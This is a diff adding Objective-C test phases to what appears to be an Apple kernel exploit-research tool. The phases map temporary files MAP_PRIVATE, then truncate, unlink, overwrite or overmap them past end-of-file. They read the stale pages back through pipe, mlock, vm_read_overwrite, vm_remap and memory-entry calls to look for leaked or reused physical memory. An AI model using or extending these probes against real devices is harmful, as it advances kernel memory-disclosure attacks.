@@ -1231,6 +1231,162 @@ typedef kern_return_t (*KPVmMapFn)(vm_map_t target_task, vm_address_t *address, 
                     unlink(snapPath5.fileSystemRepresentation);
                 }
 
+                // Phase 2C.6a: Fault ONLY AFTER ftruncate(0) + unlink + 0xEE block reuse (via pipe write / mlock / vm_read_overwrite)
+                [KPLog.shared append:@"[kernel.mitigations] Phase 2C.6 fileSnapTruncBeforeFault start"];
+                NSString *snapPath6 = [NSTemporaryDirectory() stringByAppendingPathComponent:[NSString stringWithFormat:@"kp5_snap_tbf_%d.bin", getpid()]];
+                int wfd6 = open(snapPath6.fileSystemRepresentation, O_RDWR | O_CREAT | O_TRUNC, 0600);
+                if (wfd6 >= 0) {
+                    fcntl(wfd6, F_NOCACHE, 1);
+                    ssize_t w60 = write(wfd6, buf0, ps);
+                    ssize_t w61 = write(wfd6, buf1, ps);
+                    fsync(wfd6);
+                    close(wfd6);
+                    int rfd6 = open(snapPath6.fileSystemRepresentation, O_RDONLY);
+                    int tfd6 = open(snapPath6.fileSystemRepresentation, O_RDWR);
+                    if (rfd6 >= 0 && tfd6 >= 0 && w60 == (ssize_t)ps && w61 == (ssize_t)ps) {
+                        fcntl(rfd6, F_NOCACHE, 1);
+                        void *tbfPriv = mmap(NULL, ps * 2, PROT_READ, MAP_PRIVATE, rfd6, 0);
+                        uint8_t tbfMc0[2] = {0xff, 0xff}, tbfMc1[2] = {0xff, 0xff};
+                        if (tbfPriv != MAP_FAILED) {
+                            msync(tbfPriv, ps * 2, MS_INVALIDATE);
+                            madvise(tbfPriv, ps * 2, MADV_DONTNEED);
+                            if (mcFn3) mcFn3(tbfPriv, ps * 2, (char *)tbfMc0);
+                        }
+                        int tbfTrunc = ftruncate(tfd6, 0);
+                        close(rfd6); rfd6 = -1;
+                        close(tfd6); tfd6 = -1;
+                        int tbfUnl = unlink(snapPath6.fileSystemRepresentation);
+                        NSMutableArray<NSString *> *fillPaths = [NSMutableArray array];
+                        uint8_t *eeBuf = (uint8_t *)malloc(ps * 4);
+                        if (eeBuf) {
+                            memset(eeBuf, 0xEE, ps * 4);
+                            for (int fi = 0; fi < 4; fi++) {
+                                NSString *fp = [NSTemporaryDirectory() stringByAppendingPathComponent:[NSString stringWithFormat:@"kp5_snap_fill6_%d_%d.bin", getpid(), fi]];
+                                int ffd6 = open(fp.fileSystemRepresentation, O_RDWR | O_CREAT | O_TRUNC, 0600);
+                                if (ffd6 >= 0) {
+                                    fcntl(ffd6, F_NOCACHE, 1);
+                                    write(ffd6, eeBuf, ps * 4);
+                                    fsync(ffd6);
+                                    close(ffd6);
+                                    [fillPaths addObject:fp];
+                                }
+                            }
+                            free(eeBuf);
+                        }
+                        int pfd[2] = {-1, -1};
+                        ssize_t pipeWr = -1; int pipeErr = 0; uint8_t pipeByte = 0;
+                        if (tbfPriv != MAP_FAILED && pipe(pfd) == 0) {
+                            fcntl(pfd[0], F_SETFL, O_NONBLOCK);
+                            fcntl(pfd[1], F_SETFL, O_NONBLOCK);
+                            pipeWr = write(pfd[1], (const uint8_t *)tbfPriv + ps, 16);
+                            if (pipeWr < 0) pipeErr = errno;
+                            if (pipeWr > 0) read(pfd[0], &pipeByte, 1);
+                            close(pfd[0]); close(pfd[1]);
+                        }
+                        int mlRc = (tbfPriv != MAP_FAILED) ? mlock((const uint8_t *)tbfPriv + ps, ps) : -1;
+                        int mlErr = (mlRc == 0) ? 0 : errno;
+                        if (mlRc == 0) munlock((const uint8_t *)tbfPriv + ps, ps);
+                        uint8_t tbfByte = 0;
+                        kern_return_t tbfRd = (tbfPriv != MAP_FAILED) ?
+                            vm_read_overwrite(mach_task_self(), (vm_address_t)tbfPriv + ps, 1, (vm_address_t)&tbfByte, &gotSz) : KERN_INVALID_ARGUMENT;
+                        if (mcFn3 && tbfPriv != MAP_FAILED) mcFn3(tbfPriv, ps * 2, (char *)tbfMc1);
+                        [report appendFormat:@"  fileSnapTruncBeforeFault(trunc0=%d,unl=%d,mc=%02x,%02x->%02x,%02x): pipe=(%zd,e=%d,b=0x%02x) mlock=(%d,e=%d) vmRd=(0x%x:0x%02x)\n",
+                         tbfTrunc, tbfUnl, tbfMc0[0], tbfMc0[1], tbfMc1[0], tbfMc1[1],
+                         pipeWr, pipeErr, pipeByte, mlRc, mlErr, tbfRd, tbfByte];
+                        for (NSString *fp in fillPaths) unlink(fp.fileSystemRepresentation);
+                        if (tbfPriv != MAP_FAILED) munmap(tbfPriv, ps * 2);
+                    }
+                    if (rfd6 >= 0) close(rfd6);
+                    if (tfd6 >= 0) close(tfd6);
+                    unlink(snapPath6.fileSystemRepresentation);
+                }
+
+                // Phase 2C.6b: ftruncate(0) + pwrite(0xDD) into SAME file before faulting MAP_PRIVATE copy
+                NSString *snapPath7 = [NSTemporaryDirectory() stringByAppendingPathComponent:[NSString stringWithFormat:@"kp5_snap_rw_%d.bin", getpid()]];
+                int wfd7 = open(snapPath7.fileSystemRepresentation, O_RDWR | O_CREAT | O_TRUNC, 0600);
+                if (wfd7 >= 0) {
+                    fcntl(wfd7, F_NOCACHE, 1);
+                    ssize_t w70 = write(wfd7, buf0, ps);
+                    ssize_t w71 = write(wfd7, buf1, ps);
+                    fsync(wfd7);
+                    close(wfd7);
+                    int rfd7 = open(snapPath7.fileSystemRepresentation, O_RDONLY);
+                    int tfd7 = open(snapPath7.fileSystemRepresentation, O_RDWR);
+                    if (rfd7 >= 0 && tfd7 >= 0 && w70 == (ssize_t)ps && w71 == (ssize_t)ps) {
+                        fcntl(rfd7, F_NOCACHE, 1);
+                        void *rwPriv = mmap(NULL, ps * 2, PROT_READ, MAP_PRIVATE, rfd7, 0);
+                        int rwTrunc = ftruncate(tfd7, 0);
+                        uint8_t *ddBuf = (uint8_t *)malloc(ps * 2);
+                        ssize_t rwPwr = -1;
+                        if (ddBuf) {
+                            memset(ddBuf, 0xDD, ps * 2);
+                            rwPwr = pwrite(tfd7, ddBuf, ps * 2, 0);
+                            fsync(tfd7);
+                            free(ddBuf);
+                        }
+                        uint8_t rwB0 = 0, rwB1 = 0;
+                        kern_return_t rwRd0 = (rwPriv != MAP_FAILED) ?
+                            vm_read_overwrite(mach_task_self(), (vm_address_t)rwPriv, 1, (vm_address_t)&rwB0, &gotSz) : KERN_INVALID_ARGUMENT;
+                        kern_return_t rwRd1 = (rwPriv != MAP_FAILED) ?
+                            vm_read_overwrite(mach_task_self(), (vm_address_t)rwPriv + ps, 1, (vm_address_t)&rwB1, &gotSz) : KERN_INVALID_ARGUMENT;
+                        int pfd7[2] = {-1, -1}; ssize_t p7Wr = -1; int p7Err = 0; uint8_t p7Byte = 0;
+                        if (rwPriv != MAP_FAILED && pipe(pfd7) == 0) {
+                            fcntl(pfd7[0], F_SETFL, O_NONBLOCK);
+                            fcntl(pfd7[1], F_SETFL, O_NONBLOCK);
+                            p7Wr = write(pfd7[1], (const uint8_t *)rwPriv + ps, 16);
+                            if (p7Wr < 0) p7Err = errno;
+                            if (p7Wr > 0) read(pfd7[0], &p7Byte, 1);
+                            close(pfd7[0]); close(pfd7[1]);
+                        }
+                        [report appendFormat:@"  fileSnapTruncRewrite(trunc0=%d,pwr=%zd): p0=(0x%x:0x%02x) p1=(0x%x:0x%02x) pipe=(%zd,e=%d,b=0x%02x)\n",
+                         rwTrunc, rwPwr, rwRd0, rwB0, rwRd1, rwB1, p7Wr, p7Err, p7Byte];
+                        if (rwPriv != MAP_FAILED) munmap(rwPriv, ps * 2);
+                    }
+                    if (rfd7 >= 0) close(rfd7);
+                    if (tfd7 >= 0) close(tfd7);
+                    unlink(snapPath7.fileSystemRepresentation);
+                }
+
+                // Phase 2C.6c: 1-page file overmapped to 4 pages (mmap > EOF) + vm_remap(COPY) + memory_entry(COPY)
+                NSString *snapPath8 = [NSTemporaryDirectory() stringByAppendingPathComponent:[NSString stringWithFormat:@"kp5_snap_over_%d.bin", getpid()]];
+                int wfd8 = open(snapPath8.fileSystemRepresentation, O_RDWR | O_CREAT | O_TRUNC, 0600);
+                if (wfd8 >= 0) {
+                    uint8_t *p1Buf = (uint8_t *)malloc(ps);
+                    ssize_t w8 = -1;
+                    if (p1Buf) {
+                        memset(p1Buf, 0x5A, ps);
+                        w8 = write(wfd8, p1Buf, ps);
+                        fsync(wfd8);
+                        free(p1Buf);
+                    }
+                    close(wfd8);
+                    int rfd8 = open(snapPath8.fileSystemRepresentation, O_RDONLY);
+                    if (rfd8 >= 0 && w8 == (ssize_t)ps) {
+                        void *ovPriv = mmap(NULL, ps * 4, PROT_READ, MAP_PRIVATE, rfd8, 0);
+                        vm_address_t ovRem = 0; vm_prot_t ovCur = 0, ovMax = 0;
+                        kern_return_t ovRemKr = (ovPriv != MAP_FAILED) ?
+                            vm_remap(mach_task_self(), &ovRem, ps * 4, 0, VM_FLAGS_ANYWHERE,
+                                     mach_task_self(), (vm_address_t)ovPriv, TRUE, &ovCur, &ovMax, VM_INHERIT_COPY) : KERN_INVALID_ARGUMENT;
+                        mach_port_t ovEnt = MACH_PORT_NULL; memory_object_size_t ovEntSz = ps * 4;
+                        kern_return_t ovMk = (makeEntryFn && ovPriv != MAP_FAILED) ?
+                            makeEntryFn(mach_task_self(), &ovEntSz, (memory_object_offset_t)(uintptr_t)ovPriv, VM_PROT_READ | 0x200000, &ovEnt, MACH_PORT_NULL) : KERN_INVALID_ARGUMENT;
+                        uint8_t ovB0 = 0, ovB1 = 0, remB1 = 0;
+                        kern_return_t ovRd0 = (ovPriv != MAP_FAILED) ?
+                            vm_read_overwrite(mach_task_self(), (vm_address_t)ovPriv, 1, (vm_address_t)&ovB0, &gotSz) : KERN_INVALID_ARGUMENT;
+                        kern_return_t ovRd1 = (ovPriv != MAP_FAILED) ?
+                            vm_read_overwrite(mach_task_self(), (vm_address_t)ovPriv + ps, 1, (vm_address_t)&ovB1, &gotSz) : KERN_INVALID_ARGUMENT;
+                        kern_return_t remRd1 = (ovRemKr == KERN_SUCCESS && ovRem) ?
+                            vm_read_overwrite(mach_task_self(), ovRem + ps, 1, (vm_address_t)&remB1, &gotSz) : KERN_INVALID_ARGUMENT;
+                        [report appendFormat:@"  fileSnapOvermapEOF(1p->4p): p0=(0x%x:0x%02x) p1=(0x%x:0x%02x) rem=(0x%x,p1=0x%x:0x%02x) entCopy=(0x%x,sz=0x%llx)\n",
+                         ovRd0, ovB0, ovRd1, ovB1, ovRemKr, remRd1, remB1, ovMk, (unsigned long long)ovEntSz];
+                        if (ovEnt != MACH_PORT_NULL) mach_port_deallocate(mach_task_self(), ovEnt);
+                        if (ovRem) vm_deallocate(mach_task_self(), ovRem, ps * 4);
+                        if (ovPriv != MAP_FAILED) munmap(ovPriv, ps * 4);
+                    }
+                    if (rfd8 >= 0) close(rfd8);
+                    unlink(snapPath8.fileSystemRepresentation);
+                }
+
                 if (seAddr) vm_deallocate(mach_task_self(), seAddr, ps * 2);
                 if (snapEntry != MACH_PORT_NULL) mach_port_deallocate(mach_task_self(), snapEntry);
                 if (remapCopy) vm_deallocate(mach_task_self(), remapCopy, ps * 2);
